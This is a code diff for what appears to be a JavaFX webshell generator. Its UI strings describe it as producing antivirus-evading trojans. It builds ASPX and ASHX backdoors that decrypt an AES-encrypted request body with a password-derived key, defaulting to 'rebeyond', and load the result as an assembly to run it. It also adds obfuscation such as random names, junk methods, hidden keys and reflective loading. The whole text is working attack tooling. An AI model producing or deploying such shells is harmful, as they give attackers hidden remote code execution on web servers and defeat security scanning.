+        sb.append("<%@ Page Language=\"C#\" %><%@Import Namespace=\"System.Reflection\"%>");
+        if (junk) {
+            sb.append("<script runat=\"server\">");
+            for (int n = 0, cnt = 1 + this.rnd.nextInt(2); n < cnt; ++n) {
+                sb.append(this.junkCsMethod(used));
+            }
+            sb.append("</script>");
+        }
+        sb.append("<%\n");
+        sb.append("Session.Add(\"k\",").append(keyExpr).append(");\n");
+        sb.append("byte[] ").append(kb).append("=Encoding.Default.GetBytes(Session[0] + \"\"),")
+          .append(cb).append("=Request.BinaryRead(Request.ContentLength);\n");
+        if (invoker == 0) {
+            sb.append("Assembly.Load(new System.Security.Cryptography.RijndaelManaged().CreateDecryptor(")
+              .append(kb).append(",").append(kb).append(").TransformFinalBlock(")
+              .append(cb).append(",0,").append(cb).append(".Length)).CreateInstance(").append(uExpr).append(").Equals(this);\n");
+        } else {
+            sb.append("System.Security.Cryptography.RijndaelManaged ").append(rm)
+              .append("=new System.Security.Cryptography.RijndaelManaged();\n");
+            sb.append("byte[] ").append(pt).append("=").append(rm).append(".CreateDecryptor(")
+              .append(kb).append(",").append(kb).append(").TransformFinalBlock(")
+              .append(cb).append(",0,").append(cb).append(".Length);\n");
+            if (invoker == 2) {
+                sb.append("object ").append(ao).append("=typeof(Assembly).GetMethod(new string(new char[]{'L','o','a','d'}),")
+                  .append("new Type[]{typeof(byte[])}).Invoke(null,new object[]{").append(pt).append("});\n");
+                sb.append("object ").append(ob).append("=((Assembly)").append(ao).append(").CreateInstance(").append(uExpr).append(");\n");
+            } else {
+                sb.append("Assembly ").append(ao).append("=Assembly.Load(").append(pt).append(");\n");
+                sb.append("object ").append(ob).append("=").append(ao).append(".CreateInstance(").append(uExpr).append(");\n");
+            }
+            sb.append(ob).append(".Equals(this);\n");
+        }
+        sb.append("%>");
+        return sb.toString();
+    }
+
+    /* ============================ CSharp (.ashx) ============================ */
+
+    @FXML
+    public void genAshxShell() {
+        try {
+            String pass = this.readPass(this.ashxPassTxt);
+            String code = this.genAshx(pass.trim(),
+                    this.ashxInvokerCmb.getSelectionModel().getSelectedIndex(),
+                    this.ashxKeyHiderCmb.getSelectionModel().getSelectedIndex(),
+                    this.ashxJunkChk.isSelected(),
+                    this.ashxRandChk.isSelected());
+            this.ashxResultTxt.setText(code);
+            this.ashxStatusLabel.setText("CSharp 免杀马生成完成（" + code.length() + " 字节）。.ashx 通用处理程序，协议与 ASPX 同源。");
+        } catch (Exception e) {
+            this.ashxStatusLabel.setText("生成失败：" + e.getMessage());
+            e.printStackTrace();
+        }
+    }
+
+    @FXML
+    public void copyAshxShell() {
+        this.copyResult(this.ashxResultTxt, this.ashxStatusLabel);
+    }
+
+    @FXML
+    public void saveAshxShell() {
+        this.saveResult(this.ashxResultTxt, this.ashxStatusLabel, "shell_free.ashx", "ASHX处理程序", "*.ashx");
+    }
+
+    private String genAshx(String pass, int invoker, int keyHider, boolean junk, boolean randVar) throws Exception {
+        String key = this.md5Hex(pass).substring(0, 16);
+        Set<String> used = new HashSet<String>();
+        String cls = randVar ? "H" + this.rndName(7) : "NodeHandler";
+        String kb = randVar ? this.freshName(used) : "k";
+        String cb = randVar ? this.freshName(used) : "c";
+        String pt = randVar ? this.freshName(used) : "p";
+        String ao = randVar ? this.freshName(used) : "a";
+        String ob = randVar ? this.freshName(used) : "o";
+        String rm = randVar ? this.freshName(used) : "r";
+        String keyExpr = this.hideKeyCs(key, keyHider);
+        String uExpr = "new string(new char[]{'U'})";
+
+        StringBuilder sb = new StringBuilder();
+        sb.append("<% @ webhandler language=\"C#\" class=\"").append(cls).append("\" %>\n\n");
+        sb.append("using System; \n");
+        sb.append("using System.Web; \n");
+        sb.append("using System.Text;\n");
+        sb.append("using System.Reflection;\n");
+        sb.append("public class ").append(cls).append(" : IHttpHandler,System.Web.SessionState.IRequiresSessionState\n{ \n");
+        sb.append("public bool IsReusable \n{ get { return true; } } \n");
+        if (junk) {
+            for (int n = 0, cnt = 1 + this.rnd.nextInt(2); n < cnt; ++n) {
+                sb.append(this.junkCsMethod(used));
+            }
+        }
+        sb.append("public void ProcessRequest(HttpContext ctx) \n{ \n");
+        sb.append("ctx.Session.Add(\"k\",").append(keyExpr).append(");\n");
+        sb.append("byte[] ").append(kb).append("=Encoding.Default.GetBytes(ctx.Session[0] + \"\"),")
+          .append(cb).append("=ctx.Request.BinaryRead(ctx.Request.ContentLength);\n");
+        if (invoker == 0) {
+            sb.append("Assembly.Load(new System.Security.Cryptography.RijndaelManaged().CreateDecryptor(")
+              .append(kb).append(",").append(kb).append(").TransformFinalBlock(")
+              .append(cb).append(",0,").append(cb).append(".Length)).CreateInstance(").append(uExpr).append(").Equals(ctx);\n");
+        } else {
+            sb.append("System.Security.Cryptography.RijndaelManaged ").append(rm)
+              .append("=new System.Security.Cryptography.RijndaelManaged();\n");
+            sb.append("byte[] ").append(pt).append("=").append(rm).append(".CreateDecryptor(")
+              .append(kb).append(",").append(kb).append(").TransformFinalBlock(")
+              .append(cb).append(",0,").append(cb).append(".Length);\n");
+            if (invoker == 2) {
+                sb.append("object ").append(ao).append("=typeof(Assembly).GetMethod(new string(new char[]{'L','o','a','d'}),")
+                  .append("new Type[]{typeof(byte[])}).Invoke(null,new object[]{").append(pt).append("});\n");
+                sb.append("object ").append(ob).append("=((Assembly)").append(ao).append(").CreateInstance(").append(uExpr).append(");\n");
+            } else {
+                sb.append("Assembly ").append(ao).append("=Assembly.Load(").append(pt).append(");\n");
+                sb.append("object ").append(ob).append("=").append(ao).append(".CreateInstance(").append(uExpr).append(");\n");
+            }
+            sb.append(ob).append(".Equals(ctx);\n");
+        }
+        sb.append("} \n}");
+        return sb.toString();
+    }
+
+    /* ============================ 公共小工具 ============================ */
+
+    private String hideKeyCs(String key, int mode) {
+        if (mode == 1) {
+            return "new string(new char[]" + this.charList(key) + ")";
+        }
+        if (mode == 2) {
+            String b64 = Base64.getEncoder().encodeToString(key.getBytes(Charset.forName("UTF-8")));
+            return "Encoding.Default.GetString(Convert.FromBase64String(\"" + b64 + "\"))";
+        }
+        return this.concatSplit(key, "\"", "+");
+    }
+
+    private String charList(String s) {
+        StringBuilder sb = new StringBuilder();
+        sb.append("{");
+        for (int i = 0; i < s.length(); ++i) {
+            if (i > 0) {
+                sb.append(",");
+            }
+            sb.append("'").append(s.charAt(i)).append("'");
+        }
+        sb.append("}");
+        return sb.toString();
+    }
+
+    private String concatSplit(String s, String quote, String joiner) {
+        StringBuilder sb = new StringBuilder();
+        int pos = 0;
+        while (pos < s.length()) {
+            int step = 2 + this.rnd.nextInt(4);
+            int end = Math.min(s.length(), pos + step);
+            if (sb.length() > 0) {
+                sb.append(joiner);
+            }
+            sb.append(quote).append(s, pos, end).append(quote);
+            pos = end;
+        }
+        return sb.toString();
+    }
+
+    private String chrAssembly(String key) {
+        StringBuilder sb = new StringBuilder();
+        for (int i = 0; i < key.length(); ++i) {
+            if (i > 0) {
+                sb.append(".");
+            }
+            sb.append("chr(").append((int) key.charAt(i)).append(")");
+        }
+        return sb.toString();
+    }
+
+    private String splitStr(String s) {
+        return this.concatSplit(s, "'", ".");
+    }
+
+    private String junkJavaMethod(Set<String> used) {
+        String f = this.freshName(used);
+        String a = this.freshName(used);
+        String b = this.freshName(used);
+        int n = 3 + this.rnd.nextInt(10);
+        String seed = this.rndStr(24 + this.rnd.nextInt(40));
+        StringBuilder sb = new StringBuilder();
+        sb.append("private String ").append(f).append("(int ").append(a).append("){int ").append(b).append("=").append(n).append(";");
+        sb.append("return \"").append(seed).append("\".substring(").append(b).append(" % ").append(seed.length()).append(",1);}");
+        return sb.toString();
+    }
+
+    private String junkCsMethod(Set<String> used) {
+        String f = this.freshName(used);
+        String a = this.freshName(used);
+        String b = this.freshName(used);
+        int n = 3 + this.rnd.nextInt(10);
+        String seed = this.rndStr(24 + this.rnd.nextInt(40));
+        StringBuilder sb = new StringBuilder();
+        sb.append("private string ").append(f).append("(int ").append(a).append("){int ").append(b).append("=").append(n).append(";");
+        sb.append("return \"").append(seed).append("\".Substring(").append(b).append(" % ").append(seed.length()).append(",1);}");
+        return sb.toString();
+    }
+
+    private String junkFunction(Set<String> used) {
+        String fname = this.freshName(used);
+        String a = this.freshVar(used).substring(1);
+        String b = this.freshVar(used).substring(1);
+        String c = this.freshVar(used).substring(1);
+        int n = 3 + this.rnd.nextInt(10);
+        String seed = this.rndStr(24 + this.rnd.nextInt(40));
+        StringBuilder sb = new StringBuilder();
+        sb.append("function ").append(fname).append("($").append(a).append("=null){");
+        sb.append("$").append(b).append("=0;");
+        sb.append("for($").append(c).append("=0;$").append(c).append("<").append(n).append(";$").append(c).append("++){$").append(b).append("+=").append(this.rnd.nextInt(97) + 3).append(";$").append(b).append("^=").append(this.rnd.nextInt(31) + 1).append(";}");
+        sb.append("return substr('").append(seed).append("',$").append(b).append(" % ").append(seed.length()).append(",1);");
+        sb.append("}\n");
+        return sb.toString();
+    }
+
+    private String junkClass(Set<String> used) {
+        String cname = this.freshName(used);
+        String field = this.freshName(used);
+        String method = this.freshName(used);
+        String param = this.freshName(used);
+        int seed = this.rnd.nextInt(900) + 100;
+        StringBuilder sb = new StringBuilder();
+        sb.append("class ").append(cname).append("{private $").append(field).append(";");
+        sb.append("public function __construct(){$this->").append(field).append("=").append(seed).append(";}");
+        sb.append("public function ").append(method).append("($").append(param).append("=null){return $this->").append(field).append("+").append(this.rnd.nextInt(50) + 1).append(";}");
+        sb.append("}\n");
+        return sb.toString();
+    }
+
+    private String freshVar(Set<String> used) {
+        while (true) {
+            String name = "$" + this.rndName(4 + this.rnd.nextInt(4));
+            if (!used.contains(name) && !this.isReserved(name)) {
+                used.add(name);
+                return name;
+            }
+        }
+    }
+
+    private String freshName(Set<String> used) {
+        while (true) {
+            String name = this.rndName(5 + this.rnd.nextInt(5));
+            if (!used.contains(name) && !this.isReserved(name)) {
+                used.add(name);
+                return name;
+            }
+        }
+    }
+
+    private boolean isReserved(String name) {
+        for (String reserved : PHP_RESERVED) {
+            if (reserved.equals(name.toLowerCase())) {
+                return true;
+            }
+        }
+        return false;
+    }
+
+    private String rndName(int len) {
+        String letters = "abcdefghijklmnopqrstuvwxyz";
+        String pool = "abcdefghijklmnopqrstuvwxyz0123456789";
+        StringBuilder sb = new StringBuilder();
+        sb.append(letters.charAt(this.rnd.nextInt(letters.length())));
+        for (int i = 1; i < len; ++i) {
+            sb.append(pool.charAt(this.rnd.nextInt(pool.length())));
+        }
+        return sb.toString();
+    }
+
+    private String rndStr(int len) {
+        String pool = "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789";
+        StringBuilder sb = new StringBuilder();
+        for (int i = 0; i < len; ++i) {
+            sb.append(pool.charAt(this.rnd.nextInt(pool.length())));
+        }
+        return sb.toString();
+    }
+
+    private String rndHex(int len) {
+        String pool = "0123456789abcdef";
+        StringBuilder sb = new StringBuilder();
+        for (int i = 0; i < len; ++i) {
+            sb.append(pool.charAt(this.rnd.nextInt(pool.length())));
+        }
+        return sb.toString();
+    }
+
+    private String readPass(TextField field) {
+        String pass = field.getText();
+        if (pass == null || pass.trim().equals("")) {
+            return "rebeyond";
+        }
+        return pass.trim();
+    }
+
+    private void copyResult(TextArea area, Label status) {
+        String code = area.getText();
+        if (code == null || code.equals("")) {
+            status.setText("请先生成。");
+            return;
+        }
+        ClipboardContent content = new ClipboardContent();
+        content.putString(code);
+        Clipboard.getSystemClipboard().setContent(content);
+        status.setText("已复制到剪贴板。");
+    }
+
+    private void saveResult(TextArea area, Label status, String initName, String filterName, String pattern) {
+        String code = area.getText();
+        if (code == null || code.equals("")) {
+            status.setText("请先生成。");
+            return;
+        }
+        try {
+            FileChooser chooser = new FileChooser();
+            chooser.setTitle("保存免杀马");
+            chooser.setInitialFileName(initName);
+            chooser.getExtensionFilters().add(new FileChooser.ExtensionFilter(filterName, pattern));
+            File file = chooser.showSaveDialog(area.getScene().getWindow());
+            if (file != null) {
+                Files.write(file.toPath(), code.getBytes(Charset.forName("UTF-8")));
+                status.setText("已保存：" + file.getAbsolutePath());
+            }
+        } catch (Exception e) {
+            status.setText("保存失败：" + e.getMessage());
+            e.printStackTrace();
+        }
+    }
+
+    private String md5Hex(String s) throws Exception {
+        byte[] digest = MessageDigest.getInstance("MD5").digest(s.getBytes("UTF-8"));
+        StringBuilder sb = new StringBuilder();
+        for (byte b : digest) {
+            sb.append(String.format("%02x", b));
+        }
+        return sb.toString();
+    }
+}
